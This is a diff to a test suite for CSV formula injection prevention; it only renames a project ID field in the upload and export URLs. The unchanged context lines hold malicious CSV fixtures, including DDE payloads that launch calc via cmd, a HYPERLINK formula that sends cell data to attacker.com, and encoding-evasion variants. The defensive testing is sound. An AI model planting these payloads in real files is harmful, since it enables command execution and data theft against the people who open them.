@@ -39,7 +39,7 @@ class TestCSVFormulaInjectionPrevention:
 """
         # Upload via CSV bulk endpoint
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -64,7 +64,7 @@ class TestCSVFormulaInjectionPrevention:
 @SUM(1+9)*cmd|'/c calc'!A1,blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -85,7 +85,7 @@ class TestCSVFormulaInjectionPrevention:
 +1+1+cmd|'/c calc'!A1,blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -106,7 +106,7 @@ class TestCSVFormulaInjectionPrevention:
 -1+9,blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -126,7 +126,7 @@ class TestCSVFormulaInjectionPrevention:
         """Test that exported CSV has formulas escaped (not raw)."""
         # Create a post with potentially formula-like content
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/posts",
+            f"/api/v1/projects/{test_project['id']}/posts",
             json={
                 "topic": "=2+5",  # User input with formula-like content
                 "channel": "blog",
@@ -139,7 +139,7 @@ class TestCSVFormulaInjectionPrevention:
 
         # Export posts to CSV
         export_response = await authenticated_client.get(
-            f"/api/v1/projects/{test_project['_id']}/export/csv"
+            f"/api/v1/projects/{test_project['id']}/export/csv"
         )
 
         assert export_response.status_code == 200
@@ -159,7 +159,7 @@ class TestCSVFormulaInjectionPrevention:
 Normal Topic,blog,=1+1 - this is an instruction
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -182,7 +182,7 @@ Normal Topic,blog,=1+1 - this is an instruction
 Normal\x00Topic,blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -209,7 +209,7 @@ class TestCSVInjectionErrorMessages:
 =HYPERLINK("http://attacker.com/steal?data="&A1,"Click"),blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -236,7 +236,7 @@ class TestCSVInjectionEdgeCases:
 \xc2\xa0=2+5,blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -260,7 +260,7 @@ class TestCSVInjectionEdgeCases:
 Normal Topic\r\n=2+5,blog
 """
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
@@ -284,7 +284,7 @@ Normal Topic\r\n=2+5,blog
 "=cmd|'/c calc'!A1","instagram"
 '''
         response = await authenticated_client.post(
-            f"/api/v1/projects/{test_project['_id']}/bulk-upload",
+            f"/api/v1/projects/{test_project['id']}/bulk-upload",
             files={"file": ("malicious.csv", malicious_csv, "text/csv")}
         )
 
